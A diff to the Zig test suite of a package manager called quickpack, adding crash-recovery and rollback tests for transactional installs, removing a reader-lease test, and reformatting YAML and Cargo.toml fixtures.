+        const lock_bytes = try cwd.readFileAlloc(io, manifest.LOCK_FILE, alloc, .limited(4 * 1024 * 1024));
+        defer alloc.free(lock_bytes);
+        var lf = try manifest.Lockfile.parseFromYaml(alloc, lock_bytes);
+        defer lf.deinit();
+        activation.test_post_move_hook = Hooks.failCommitMove;
+        defer activation.test_post_move_hook = null;
+        try std.testing.expectError(
+            error.SyncFailed,
+            fetcher.installTransactional(alloc, io, &m, &lf, &.{}, "cpu", .{}),
+        );
+    }
+    const prev_p04 = try cwd.readFileAlloc(io, ".quickpack/.qpk-previous", alloc, .limited(128));
+    defer alloc.free(prev_p04);
+    const slot_p04 = try std.fmt.allocPrint(alloc, ".qpk-history/{s}/store", .{prev_p04});
+    defer alloc.free(slot_p04);
+    _ = try cwd.statFile(io, slot_p04, .{});
+    _ = try gc_mod.collect(alloc, io, true);
+    try fetcher.rollback(alloc, io);
+    const rolled_data = try cwd.readFileAlloc(io, ".quickpack/libs/fixture/data", alloc, .limited(64));
+    defer alloc.free(rolled_data);
+    try std.testing.expectEqualStrings("v1\n", rolled_data);
+
+    // P05: frozen replay with a cold package store and an after-swap failure keeps .qpk-previous resolvable.
+    try cwd.writeFile(io, .{ .sub_path = "upstream/data", .data = "v1\n" });
+    try cwd.deleteTree(io, ".quickpack/libs/fixture");
+    {
+        const lock_bytes = try cwd.readFileAlloc(io, manifest.LOCK_FILE, alloc, .limited(4 * 1024 * 1024));
+        defer alloc.free(lock_bytes);
+        var lf = try manifest.Lockfile.parseFromYaml(alloc, lock_bytes);
+        defer lf.deinit();
+        const exp_fp = lf.resolution.?;
+        activation.test_post_exchange_hook = Hooks.failExchange;
+        defer activation.test_post_exchange_hook = null;
+        try std.testing.expectError(
+            error.SyncFailed,
+            fetcher.installTransactional(alloc, io, &m, &lf, &.{}, "cpu", .{
+                .expected_fingerprint = exp_fp,
+            }),
+        );
+    }
+    // Recover via Generation.open; .qpk-previous must still resolve and gc.collect must succeed.
+    {
+        var rec = try fetcher.openGeneration(alloc, io);
+        defer rec.deinit();
+    }
+    const prev_p05 = try cwd.readFileAlloc(io, ".quickpack/.qpk-previous", alloc, .limited(128));
+    defer alloc.free(prev_p05);
+    const slot_p05 = try std.fmt.allocPrint(alloc, ".qpk-history/{s}/store", .{prev_p05});
+    defer alloc.free(slot_p05);
+    _ = try cwd.statFile(io, slot_p05, .{});
+    _ = try gc_mod.collect(alloc, io, true);
+    const frozen_data = try cwd.readFileAlloc(io, ".quickpack/libs/fixture/data", alloc, .limited(64));
+    defer alloc.free(frozen_data);
+    try std.testing.expectEqualStrings("v1\n", frozen_data);
+
+    // #690 r2: if exchangeDurable fails AND lstat of live_dir returns .unknown (e.g. EIO),
+    // publish MUST fail closed as .recovery_required and keep pending/journal + the history slot.
+    try cwd.writeFile(io, .{ .sub_path = "upstream/data", .data = "v3-stat-unknown\n" });
+    {
+        const UnknownHooks = struct {
+            fn liveUnknown(path: []const u8) ?activation.DirInodeState {
+                if (std.mem.eql(u8, path, manifest.STORE_DIR)) return .unknown;
+                return null;
+            }
+        };
+        var lf = manifest.Lockfile.init(alloc);
+        defer lf.deinit();
+        activation.test_post_exchange_hook = Hooks.failExchange;
+        defer activation.test_post_exchange_hook = null;
+        activation.test_dir_inode_override = UnknownHooks.liveUnknown;
+        defer activation.test_dir_inode_override = null;
+        try std.testing.expectError(
+            error.SyncFailed,
+            fetcher.installTransactional(alloc, io, &m, &lf, &.{}, "cpu", .{}),
+        );
+    }
+    // Pending, journal, and the displaced history slot MUST all still exist before recovery.
+    _ = try cwd.statFile(io, ".qpk-history/pending", .{});
+    _ = try cwd.statFile(io, ".qpk-history/journal", .{});
+    {
+        var rec = try fetcher.openGeneration(alloc, io);
+        defer rec.deinit();
+    }
+    const prev_unk = try cwd.readFileAlloc(io, ".quickpack/.qpk-previous", alloc, .limited(128));
+    defer alloc.free(prev_unk);
+    const slot_unk = try std.fmt.allocPrint(alloc, ".qpk-history/{s}/store", .{prev_unk});
+    defer alloc.free(slot_unk);
+    _ = try cwd.statFile(io, slot_unk, .{});
+    const unk_data = try cwd.readFileAlloc(io, ".quickpack/libs/fixture/data", alloc, .limited(64));
+    defer alloc.free(unk_data);
+    try std.testing.expectEqualStrings("v3-stat-unknown\n", unk_data);
 }
 
 test "quickpack.fetcher: sha256Path covers symlinks, nested .git, file modes, depth limit, and unreadable entries" {
@@ -3705,69 +3955,6 @@ test "quickpack.fetcher: sha256Path covers symlinks, nested .git, file modes, de
     try std.testing.expectError(fetcher.FetchError.PathEscape, fetcher.sha256Path(alloc, deep));
 }
 
-test "quickpack.activation: reader lease shares project, pins store across releaseProject, and recovers pending" {
-    const alloc = std.testing.allocator;
-    const io = std.testing.io;
-    const cwd = std.Io.Dir.cwd();
-    var tmp = std.testing.tmpDir(.{});
-    defer tmp.cleanup();
-    const root = try std.fmt.allocPrintSentinel(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path}, 0);
-    defer alloc.free(root);
-    const hist = try std.fmt.allocPrint(alloc, "{s}/.qpk-history", .{root});
-    defer alloc.free(hist);
-    const store = try std.fmt.allocPrintSentinel(alloc, "{s}/.quickpack", .{root}, 0);
-    defer alloc.free(store);
-    try cwd.createDirPath(io, hist);
-    try cwd.createDirPath(io, store);
-
-    const State = struct {
-        recovered: usize = 0,
-        hist_dir: []const u8,
-        fn recover(ctx: *anyopaque, io_arg: std.Io) anyerror!void {
-            const self: *@This() = @ptrCast(@alignCast(ctx));
-            self.recovered += 1;
-            var buf: [std.fs.max_path_bytes]u8 = undefined;
-            const pending = try std.fmt.bufPrint(&buf, "{s}/pending", .{self.hist_dir});
-            std.Io.Dir.cwd().deleteFile(io_arg, pending) catch {};
-        }
-    };
-    var state = State{ .hist_dir = hist };
-
-    // 1. Concurrent shared leases succeed and block exclusive writers on both project and store.
-    var lease1 = try activation.acquireReaderLease(io, root, hist, store, @ptrCast(&state), State.recover);
-    defer lease1.deinit();
-    var lease2 = try activation.acquireReaderLease(io, root, hist, store, @ptrCast(&state), State.recover);
-    defer lease2.deinit();
-    try std.testing.expectEqual(@as(usize, 0), state.recovered);
-    try std.testing.expectError(error.InstallBusy, activation.acquireExclusive(root));
-    try std.testing.expectError(error.InstallBusy, activation.acquireExclusive(store));
-
-    // 2. Dropping project lock allows project writers while store inode remains pinned until deinit.
-    lease1.releaseProject();
-    lease2.releaseProject();
-    const wfd = try activation.acquireExclusive(root);
-    activation.release(wfd);
-    try std.testing.expectError(error.InstallBusy, activation.acquireExclusive(store));
-
-    lease1.deinit();
-    lease2.deinit();
-    const sfd = try activation.acquireExclusive(store);
-    activation.release(sfd);
-
-    // 3. Pending journal triggers exclusive recovery before downgrading to shared reader lease.
-    const pending_path = try std.fmt.allocPrint(alloc, "{s}/pending", .{hist});
-    defer alloc.free(pending_path);
-    try cwd.writeFile(io, .{ .sub_path = pending_path, .data = "pending" });
-    var lease3 = try activation.acquireReaderLease(io, root, hist, store, @ptrCast(&state), State.recover);
-    defer lease3.deinit();
-    try std.testing.expectEqual(@as(usize, 1), state.recovered);
-    try std.testing.expect(!activation.hasPendingRecovery(io, hist));
-    try std.testing.expectError(error.InstallBusy, activation.acquireExclusive(root));
-    var lease4 = try activation.acquireReaderLease(io, root, hist, store, @ptrCast(&state), State.recover);
-    defer lease4.deinit();
-    try std.testing.expectEqual(@as(usize, 1), state.recovered);
-}
-
 test "quickpack.activation: hasPendingRecovery handles missing, regular, symlink, FIFO, and non-dir history" {
     const alloc = std.testing.allocator;
     const io = std.testing.io;
@@ -3839,7 +4026,6 @@ test "quickpack.activation: hasPendingRecovery handles missing, regular, symlink
     try cwd.deleteFile(io, journal);
     try std.testing.expect(!activation.hasPendingRecovery(io, abs_hist));
 }
-
 test "quickpack.fetcher: R24 single-owner pin rule refuses moving refs, unpinned locks, and floating defaults" {
     const alloc = std.testing.allocator;
     const io = std.testing.io;
@@ -6043,12 +6229,12 @@ test "quickpack.recipe (#561): reserved qpk run output keys QPK_ENDPOINT and QPK
         try tmp.dir.writeFile(io, .{
             .sub_path = "reserved-dev.yaml",
             .data =
-                \\device:
-                \\  schema_version: 1
-                \\  endpoints: [metal]
-                \\  overrides:
-                \\    QPK_DEVICE: forged-device
-                \\
+            \\device:
+            \\  schema_version: 1
+            \\  endpoints: [metal]
+            \\  overrides:
+            \\    QPK_DEVICE: forged-device
+            \\
             ,
         });
         const ppath = try std.fmt.allocPrint(alloc, "{s}/reserved-dev.yaml", .{root});
@@ -6230,8 +6416,7 @@ test "PG-0Q (#587): no shipped consumer quickpack.yaml declares quickmetal backe
 
     // Refuses a repo-only reference (`repo: quicksilver-ai/quickmetal-plugin`) even when name/subdir/path/url don't match.
     {
-        var m_repo = try manifest.Manifest.parseFromYaml(
-            alloc,
+        var m_repo = try manifest.Manifest.parseFromYaml(alloc,
             \\package:
             \\  name: consumer_repo_only
             \\  version: 0.1.0
@@ -6391,14 +6576,14 @@ test "#496: license.zig Cargo license-file/workspace inheritance, Cargo.toml fin
         try tmp.dir.writeFile(io, .{
             .sub_path = "cargo_ws_lf/Cargo.toml",
             .data =
-                \\[workspace.package]
-                \\license-file = "WS_NOTICE.txt"
-                \\
-                \\[package]
-                \\name = "ws_lf_demo"
-                \\version = "0.1.0"
-                \\license-file.workspace = true
-                \\
+            \\[workspace.package]
+            \\license-file = "WS_NOTICE.txt"
+            \\
+            \\[package]
+            \\name = "ws_lf_demo"
+            \\version = "0.1.0"
+            \\license-file.workspace = true
+            \\
             ,
         });
         try tmp.dir.writeFile(io, .{ .sub_path = "cargo_ws_lf/WS_NOTICE.txt", .data = apache_body });
